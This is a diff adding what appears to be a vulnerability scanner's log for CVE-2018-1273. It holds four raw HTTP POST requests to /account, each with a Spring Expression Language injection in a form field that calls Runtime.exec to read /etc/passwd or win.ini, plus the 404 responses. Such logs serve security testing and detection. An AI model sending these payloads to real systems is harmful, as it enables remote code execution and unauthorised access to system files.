@@ -1,0 +1,80 @@
+[CVE-2018-1273] Dumped HTTP request for http://gateway:8080/account
+
+
+POST /account HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36
+Content-Length: 114
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+name[#this.getClass().forName('java.lang.Runtime').getRuntime().exec('type+C%3A%5C%2FWindows%5C%2Fwin.ini')]=kbowe
+[CVE-2018-1273] Dumped HTTP response http://gateway:8080/account
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 138
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.682+00:00","path":"/account","status":404,"error":"Not Found","message":null,"requestId":"dbd335d1-363"}
+[CVE-2018-1273] Dumped HTTP request for http://gateway:8080/account
+
+
+POST /account HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (SS; Linux i686; rv:121.0) Gecko/20100101 Firefox/121.0
+Content-Length: 98
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+name[#this.getClass().forName('java.lang.Runtime').getRuntime().exec('cat+%2Fetc%2Fpasswd')]=sqjym
+[CVE-2018-1273] Dumped HTTP response http://gateway:8080/account
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 138
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.856+00:00","path":"/account","status":404,"error":"Not Found","message":null,"requestId":"d9a5c210-389"}
+[CVE-2018-1273] Dumped HTTP request for http://gateway:8080/account
+
+
+POST /account HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (CentOS; Linux i686; rv:122.0) Gecko/20100101 Firefox/122.0
+Content-Length: 98
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+name[#this.getClass().forName('java.lang.Runtime').getRuntime().exec('cat+%2Fetc%2Fpasswd')]=xujlt
+[CVE-2018-1273] Dumped HTTP response http://gateway:8080/account
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 138
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.871+00:00","path":"/account","status":404,"error":"Not Found","message":null,"requestId":"af64d6ee-400"}
+[CVE-2018-1273] Dumped HTTP request for http://gateway:8080/account
+
+
+POST /account HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64; rv:83.0) Gecko/20100101 Firefox/83.0
+Content-Length: 114
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Accept-Encoding: gzip
+
+name[#this.getClass().forName('java.lang.Runtime').getRuntime().exec('type+C%3A%5C%2FWindows%5C%2Fwin.ini')]=bldmz
+[CVE-2018-1273] Dumped HTTP response http://gateway:8080/account
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 138
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:10.765+00:00","path":"/account","status":404,"error":"Not Found","message":null,"requestId":"d751367c-484"}
